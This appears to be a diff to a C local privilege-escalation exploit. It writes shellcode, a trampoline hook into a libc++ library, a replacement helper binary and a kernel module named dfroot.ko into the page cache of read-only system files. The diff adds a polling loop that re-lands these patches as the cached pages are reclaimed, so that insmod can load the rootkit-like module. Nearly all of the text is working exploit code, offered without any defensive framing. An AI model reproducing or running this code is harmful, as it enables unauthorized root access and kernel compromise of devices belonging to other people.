@@ -35,15 +35,25 @@ static uint32_t g_spi;
 static uint8_t  g_aes_key[32];
 static uint32_t g_seq = 1;
 static size_t   g_ko_len;    /* embedded module size, set by patch_ko() */
+static char    *g_ko_patched; /* padded ko bytes, kept for re-patching */
+static size_t   g_ko_padded;
+/* Page-cache patches decay (clean, reclaimable pages), so the poll loop
+ * re-lands them continuously; silence the per-block success spam then. */
+static int      g_quiet;
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_aligned;
     uint8_t     tramp_orig[16];
+    /* The patched 16-byte trampoline as written - re-landed verbatim by
+     * the poll loop below (page-cache patches decay, see re_patch). */
+    uint8_t     tramp_blk[16];
     uint64_t    shell_off;
     uint32_t    shell_padded;
     /* 32-bit ARM + Thumb shellcode blobs are ~1 KB each after pad16; the
-     * restore buffer holds the original cave content for exactly one hook. */
+     * restore buffer holds the original cave content for exactly one hook.
+     * shell_patched holds the patched bytes for the same reason. */
     char        shell_orig[2048];
+    char        shell_patched[2048];
     int         valid;
 };
 
@@ -242,7 +252,7 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
     close(pfd[0]); close(pfd[1]);
     if (!use_helper) close(file_fd);
     close(sk_send);
-    if (rc == 0) printf("patched %zu bytes to %s+0x%llx\n", len, path,
+    if (rc == 0 && !g_quiet) printf("patched %zu bytes to %s+0x%llx\n", len, path,
            (unsigned long long)foff);
     return rc;
 }
@@ -373,7 +383,8 @@ static int patch_helper(void) {
     const char *cd_base = strrchr(kCrashDump, '/');
     cd_base = cd_base ? cd_base + 1 : kCrashDump;
     if (!buf) { printf("patch: %s - pad16 alloc failed\n", cd_base); return -1; }
-    printf("patch: %s <- splicehelper (%zu bytes)\n", cd_base, len);
+    if (!g_quiet)
+        printf("patch: %s <- splicehelper (%zu bytes)\n", cd_base, len);
     int ret = patch_file_cbc(kCrashDump, buf, len, 0, 0);
     if (ret) { free(buf); printf("patch: %s patch failed: %d\n", cd_base, ret); return ret; }
 
@@ -419,9 +430,17 @@ static int patch_ko(void) {
     if (!buf) { printf("patch: ko pad16 alloc failed\n"); return -1; }
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
-    free(buf);
-    if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
-    return ret;
+    if (ret) {
+        free(buf);
+        printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
+        return ret;
+    }
+    /* Keep the padded ko for the poll-loop re-patch: its page-cache copy
+     * decays within seconds, and insmod must read a complete module. */
+    free(g_ko_patched);
+    g_ko_patched = buf;
+    g_ko_padded  = len;
+    return 0;
 }
 
 static void cleanup(void) {
@@ -618,6 +637,7 @@ static int patch_hook(const char *lib, const char *sym,
     restore->shell_off     = shell_off;
     restore->shell_padded  = (uint32_t)padded;
     restore->tramp_aligned = aligned;
+    memcpy(restore->shell_patched, buf, padded);
     restore->valid         = 1;
 
     printf("patch: %s <- shellcode (%zu bytes)\n", lib, padded);
@@ -630,6 +650,7 @@ static int patch_hook(const char *lib, const char *sym,
     uint8_t blk[16];
     memcpy(blk, restore->tramp_orig, 16);
     memcpy(&blk[pos], &hook_insn, 4);
+    memcpy(restore->tramp_blk, blk, 16);
     printf("patch: %s <- trampoline (16 bytes)\n", lib);
     int ret2 = patch_file_cbc(lib, (char *)blk, 16, (off64_t)aligned, 0);
     if (ret2) printf("patch: %s trampoline patch failed: %d\n", lib, ret2);
@@ -790,8 +811,8 @@ static int exploit(void) {
     if (hook_rc) goto done;
 
     rc = 2;
-    usleep(500000);
-    
+    usleep(50000);
+
     printf("\n=== init  ===\n");
     createOrphanProcess();
 
@@ -802,10 +823,10 @@ static int exploit(void) {
     } markers[] = {
         { "/dev/df",    "libc++: loading custom module",                    -1 },
         { "/dev/dfp0",  "blob: init entered shellcode",                     -1 },
-        { "/dev/dfp1",  "blob: mutex /dev/df created",                      -1 },
+        { "/dev/dfp1",  "blob: gate /dev/dfg0 created (insmod attempt)",    -1 },
         { "/dev/dfp2",  "blob: clone parent returning",                     -1 },
         { "/dev/dfp3",  "blob: grandchild execve insmod",                   -1 },
-        { "/dev/dfp4",  "blob: mutex exists, replaying window",             -1 },
+        { "/dev/dfp4",  "blob: retry pass, replaying window",               -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
@@ -823,6 +844,25 @@ static int exploit(void) {
 
     for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
         usleep(10000);
+        /* Page-cache patches land as CLEAN pages: reclaim drops them and
+         * the EROFS original reappears (this is what killed init on grass
+         * - a half-decayed mix executed as code). Re-land the hook pages
+         * every iteration and the ko every 500 ms; the blob re-attempts
+         * insmod on every hook call until the module actually loads. */
+        if (g_libcxx_r.valid) {
+            g_quiet = 1;
+            patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_patched,
+                           g_libcxx_r.shell_padded,
+                           (off64_t)g_libcxx_r.shell_off, 0);
+            patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_blk, 16,
+                           (off64_t)g_libcxx_r.tramp_aligned, 0);
+            if (elapsed % 500 == 0 && g_ko_patched) {
+                patch_helper();
+                patch_file_cbc(libcxx_ko_target, g_ko_patched, g_ko_padded,
+                               0, 1);
+            }
+            g_quiet = 0;
+        }
         for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
             if (!seen[j] && access(markers[j].path, F_OK) == 0) {
                 seen[j] = 1;
